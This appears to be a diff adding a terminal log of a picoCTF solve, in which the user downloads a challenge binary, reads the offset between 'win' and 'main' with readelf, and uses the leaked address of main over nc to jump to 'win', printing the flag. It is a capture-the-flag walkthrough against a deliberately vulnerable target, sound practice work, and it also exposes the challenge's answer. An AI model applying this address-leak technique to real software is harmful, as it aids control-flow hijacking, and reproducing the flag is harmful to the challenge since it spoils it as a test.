@@ -1,0 +1,129 @@
+krishna282-picoctf@webshell:~$ cd /tmp
+krishna282-picoctf@webshell:/tmp$ wget https://challenge-files.picoctf.net/c_rescued_float/874606797650813bcf4444cb8043b43dc08bf4c01cc1c92e239d4e82eb30f356/vuln
+--2025-10-07 23:09:52--  https://challenge-files.picoctf.net/c_rescued_float/874606797650813bcf4444cb8043b43dc08bf4c01cc1c92e239d4e82eb30f356/vuln
+Resolving challenge-files.picoctf.net (challenge-files.picoctf.net)... 3.160.5.95, 3.160.5.40, 3.160.5.64, ...
+Connecting to challenge-files.picoctf.net (challenge-files.picoctf.net)|3.160.5.95|:443... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 17264 (17K) [application/octet-stream]
+
+Saving to: 'vuln'
+vuln                                                     100%[=================================================================================================================================>]  16.86K  --.-KB/s    in 0.004s  
+2025-10-07 23:09:52 (3.95 MB/s) - 'vuln' saved [17264/17264]
+
+krishna282-picoctf@webshell:/tmp$ ls -l
+-rw-rw-r-- 1 krishna282-picoctf krishna282-picoctf 17264 Aug 21 19:57 vuln
+
+krishna282-picoctf@webshell:/tmp$ readelf vuln
+
+Symbol table '.dynsym' contains 18 entries:
+   Num:    Value          Size Type    Bind   Vis      Ndx Name
+     0: 0000000000000000     0 NOTYPE  LOCAL  DEFAULT  UND 
+     1: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+     2: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND _ITM_deregisterT[...]
+     3: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND puts@GLIBC_2.2.5 (2)
+     4: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+     5: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND __[...]@GLIBC_2.4 (3)
+     6: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+     7: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND fgetc@GLIBC_2.2.5 (2)
+     8: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+     9: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+    10: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND __gmon_start__
+    11: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+    12: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND fopen@GLIBC_2.2.5 (2)
+    13: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND __[...]@GLIBC_2.7 (4)
+    14: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND exit@GLIBC_2.2.5 (2)
+    15: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND _ITM_registerTMC[...]
+    16: 0000000000004010     8 OBJECT  GLOBAL DEFAULT   26 [...]@GLIBC_2.2.5 (2)
+    17: 0000000000000000     0 FUNC    WEAK   DEFAULT  UND [...]@GLIBC_2.2.5 (2)
+
+Symbol table '.symtab' contains 78 entries:
+   Num:    Value          Size Type    Bind   Vis      Ndx Name
+     0: 0000000000000000     0 NOTYPE  LOCAL  DEFAULT  UND 
+     1: 0000000000000318     0 SECTION LOCAL  DEFAULT    1 .interp
+     2: 0000000000000338     0 SECTION LOCAL  DEFAULT    2 .note.gnu.property
+     3: 0000000000000358     0 SECTION LOCAL  DEFAULT    3 .note.gnu.build-id
+     4: 000000000000037c     0 SECTION LOCAL  DEFAULT    4 .note.ABI-tag
+     5: 00000000000003a0     0 SECTION LOCAL  DEFAULT    5 .gnu.hash
+     6: 00000000000003c8     0 SECTION LOCAL  DEFAULT    6 .dynsym
+     7: 0000000000000578     0 SECTION LOCAL  DEFAULT    7 .dynstr
+     8: 000000000000066c     0 SECTION LOCAL  DEFAULT    8 .gnu.version
+     9: 0000000000000690     0 SECTION LOCAL  DEFAULT    9 .gnu.version_r
+    10: 00000000000006d0     0 SECTION LOCAL  DEFAULT   10 .rela.dyn
+    11: 00000000000007a8     0 SECTION LOCAL  DEFAULT   11 .rela.plt
+    12: 0000000000001000     0 SECTION LOCAL  DEFAULT   12 .init
+    13: 0000000000001020     0 SECTION LOCAL  DEFAULT   13 .plt
+    14: 00000000000010e0     0 SECTION LOCAL  DEFAULT   14 .plt.got
+    15: 00000000000010f0     0 SECTION LOCAL  DEFAULT   15 .plt.sec
+    16: 00000000000011a0     0 SECTION LOCAL  DEFAULT   16 .text
+    17: 0000000000001488     0 SECTION LOCAL  DEFAULT   17 .fini
+    18: 0000000000002000     0 SECTION LOCAL  DEFAULT   18 .rodata
+    19: 00000000000020b4     0 SECTION LOCAL  DEFAULT   19 .eh_frame_hdr
+    20: 0000000000002108     0 SECTION LOCAL  DEFAULT   20 .eh_frame
+    21: 0000000000003d68     0 SECTION LOCAL  DEFAULT   21 .init_array
+    22: 0000000000003d70     0 SECTION LOCAL  DEFAULT   22 .fini_array
+    23: 0000000000003d78     0 SECTION LOCAL  DEFAULT   23 .dynamic
+    24: 0000000000003f68     0 SECTION LOCAL  DEFAULT   24 .got
+    25: 0000000000004000     0 SECTION LOCAL  DEFAULT   25 .data
+    26: 0000000000004010     0 SECTION LOCAL  DEFAULT   26 .bss
+    27: 0000000000000000     0 SECTION LOCAL  DEFAULT   27 .comment
+    28: 0000000000000000     0 FILE    LOCAL  DEFAULT  ABS crtstuff.c
+    29: 00000000000011d0     0 FUNC    LOCAL  DEFAULT   16 deregister_tm_clones
+    30: 0000000000001200     0 FUNC    LOCAL  DEFAULT   16 register_tm_clones
+    31: 0000000000001240     0 FUNC    LOCAL  DEFAULT   16 __do_global_dtors_aux
+    32: 0000000000004018     1 OBJECT  LOCAL  DEFAULT   26 completed.8061
+    33: 0000000000003d70     0 OBJECT  LOCAL  DEFAULT   22 __do_global_dtor[...]
+    34: 0000000000001280     0 FUNC    LOCAL  DEFAULT   16 frame_dummy
+    35: 0000000000003d68     0 OBJECT  LOCAL  DEFAULT   21 __frame_dummy_in[...]
+    36: 0000000000000000     0 FILE    LOCAL  DEFAULT  ABS vuln.c
+    37: 0000000000000000     0 FILE    LOCAL  DEFAULT  ABS crtstuff.c
+    38: 000000000000224c     0 OBJECT  LOCAL  DEFAULT   20 __FRAME_END__
+    39: 0000000000000000     0 FILE    LOCAL  DEFAULT  ABS 
+    40: 0000000000003d70     0 NOTYPE  LOCAL  DEFAULT   21 __init_array_end
+    41: 0000000000003d78     0 OBJECT  LOCAL  DEFAULT   23 _DYNAMIC
+    42: 0000000000003d68     0 NOTYPE  LOCAL  DEFAULT   21 __init_array_start
+    43: 00000000000020b4     0 NOTYPE  LOCAL  DEFAULT   19 __GNU_EH_FRAME_HDR
+    44: 0000000000003f68     0 OBJECT  LOCAL  DEFAULT   24 _GLOBAL_OFFSET_TABLE_
+    45: 0000000000001000     0 FUNC    LOCAL  DEFAULT   12 _init
+    46: 0000000000001480     5 FUNC    GLOBAL DEFAULT   16 __libc_csu_fini
+    47: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND putchar@@GLIBC_2.2.5
+    48: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND _ITM_deregisterT[...]
+    49: 0000000000004010     8 OBJECT  GLOBAL DEFAULT   26 stdout@@GLIBC_2.2.5
+    50: 0000000000004000     0 NOTYPE  WEAK   DEFAULT   25 data_start
+    51: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND puts@@GLIBC_2.2.5
+    52: 0000000000004010     0 NOTYPE  GLOBAL DEFAULT   25 _edata
+    53: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND fclose@@GLIBC_2.2.5
+    54: 0000000000001488     0 FUNC    GLOBAL HIDDEN    17 _fini
+    55: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND __stack_chk_fail[...]
+    56: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND printf@@GLIBC_2.2.5
+    57: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND fgetc@@GLIBC_2.2.5
+    58: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND __libc_start_mai[...]
+    59: 0000000000004000     0 NOTYPE  GLOBAL DEFAULT   25 __data_start
+    60: 0000000000001289    30 FUNC    GLOBAL DEFAULT   16 segfault_handler
+    61: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND signal@@GLIBC_2.2.5
+    62: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND __gmon_start__
+    63: 0000000000004008     0 OBJECT  GLOBAL HIDDEN    25 __dso_handle
+    64: 0000000000002000     4 OBJECT  GLOBAL DEFAULT   18 _IO_stdin_used
+    65: 0000000000001410   101 FUNC    GLOBAL DEFAULT   16 __libc_csu_init
+    66: 00000000000012a7   150 FUNC    GLOBAL DEFAULT   16 win
+    67: 0000000000004020     0 NOTYPE  GLOBAL DEFAULT   26 _end
+    68: 00000000000011a0    47 FUNC    GLOBAL DEFAULT   16 _start
+    69: 0000000000004010     0 NOTYPE  GLOBAL DEFAULT   26 __bss_start
+    70: 000000000000133d   204 FUNC    GLOBAL DEFAULT   16 main
+    71: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND setvbuf@@GLIBC_2.2.5
+    72: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND fopen@@GLIBC_2.2.5
+    73: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND __isoc99_scanf@@[...]
+    74: 0000000000000000     0 FUNC    GLOBAL DEFAULT  UND exit@@GLIBC_2.2.5
+    75: 0000000000004010     0 OBJECT  GLOBAL HIDDEN    25 __TMC_END__
+    76: 0000000000000000     0 NOTYPE  WEAK   DEFAULT  UND _ITM_registerTMC[...]
+    77: 0000000000000000     0 FUNC    WEAK   DEFAULT  UND __cxa_finalize@@[...]
+
+krishna282-picoctf@webshell:/tmp$ echo $((0x12a7-0x133d))
+-150
+
+krishna282-picoctf@webshell:/tmp$ nc rescued-float.picoctf.net 54671
+Address of main: 0x64da8c40f33d
+Enter the address to jump to, ex => 0x12345: 0x64da8c40f2a7
+Your input: 64da8c40f2a7
+You won!
+
+picoCTF{b4s1c_p051t10n_1nd3p3nd3nc3_6f4e7236}
